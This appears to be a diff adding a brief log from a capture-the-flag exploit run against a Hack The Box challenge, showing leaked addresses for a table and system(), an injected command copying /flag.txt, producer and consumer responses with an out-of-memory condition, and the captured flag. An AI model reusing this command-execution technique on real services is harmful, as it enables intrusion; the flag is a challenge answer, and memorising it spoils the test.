@@ -1,0 +1,6 @@
+fire: table=0x7fcd57cb30d8 system=0x7fcd59cc7370 cmd=b'cp /flag.txt .'
+  rotate: b'HTTP/1.1 200 OK' bytes=692
+  fire producer: b'HTTP/1.1 200 OK' bytes=403 oom=True
+  fire consumer: b'NO RESPONSE' bytes=0
+  check /flag.txt: 200 bytes=37
+FLAG: b'HTB{47168ba5d81f2692702e2a43bb485736}'
